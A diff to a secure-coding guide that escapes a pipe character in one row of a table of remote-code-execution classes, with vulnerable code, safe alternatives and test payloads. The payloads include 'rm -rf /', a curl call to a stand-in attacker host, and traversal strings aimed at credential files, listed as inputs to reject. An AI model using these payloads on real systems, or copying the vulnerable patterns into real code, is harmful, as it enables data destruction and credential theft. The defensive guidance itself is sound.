@@ -490,7 +490,7 @@ Use these starting thresholds as a baseline, tuned to actual load, downstream li
 
 | RCE class | Dangerous code | Safe alternative | Test payload | CWE |
 |---|---|---|---|---|
-| Command injection | `exec("convert " + args.filename)`, `os.system(f"process {user_input}")`, `Process.Start("cmd", "/c " + toolArg)` | `execFile("convert", [args.filename])`, `subprocess.run(["process", user_input], shell=False)` | `; rm -rf /`, `$(curl attacker.example)`, `| net user` must be rejected or treated literally | CWE-78 |
+| Command injection | `exec("convert " + args.filename)`, `os.system(f"process {user_input}")`, `Process.Start("cmd", "/c " + toolArg)` | `execFile("convert", [args.filename])`, `subprocess.run(["process", user_input], shell=False)` | `; rm -rf /`, `$(curl attacker.example)`, `\| net user` must be rejected or treated literally | CWE-78 |
 | Dynamic code evaluation | `eval(args.expression)`, `exec(tool_output)`, `new Function(args.code)()` | Sandboxed parser, AST-based evaluation, or predefined allowlist | `__import__('os').system('whoami')`, `require('child_process').exec('id')` must be rejected | CWE-94, CWE-95 |
 | Unsafe deserialization | `pickle.loads(user_data)`, `yaml.load(input, Loader=yaml.UnsafeLoader)`, `BinaryFormatter.Deserialize(stream)` | `yaml.safe_load()`, `JSON.parse()` plus schema validation. Avoid binary formats for untrusted input. | Crafted serialized payloads must be rejected or safely handled | CWE-502 |
 | Path traversal | `fs.readFile(args.path)` without validation, `open(user_path, 'w')` | Canonicalize and enforce an allowlisted base directory before read, write, or execute | `../../../../etc/passwd`, `C:\Windows\System32\config\SAM`, `..\..\..\.env` must be rejected | CWE-22 |
